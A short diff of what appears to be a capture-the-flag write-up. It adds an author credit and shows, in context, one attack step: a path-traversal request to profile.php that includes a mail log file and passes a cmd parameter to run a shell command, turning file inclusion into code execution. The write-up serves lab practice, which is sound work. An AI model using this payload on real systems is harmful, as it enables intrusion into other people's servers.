@@ -25,3 +25,11 @@ Then RCE through the LFI:
 profile.php?img=..(traversal)../var/log/mail.log&cmd=ls /var/www/html
 ```
 → find the hidden flag file.
+
+---
+
+<div align="center">
+
+**Author / Gresa Hisa**
+
+</div>
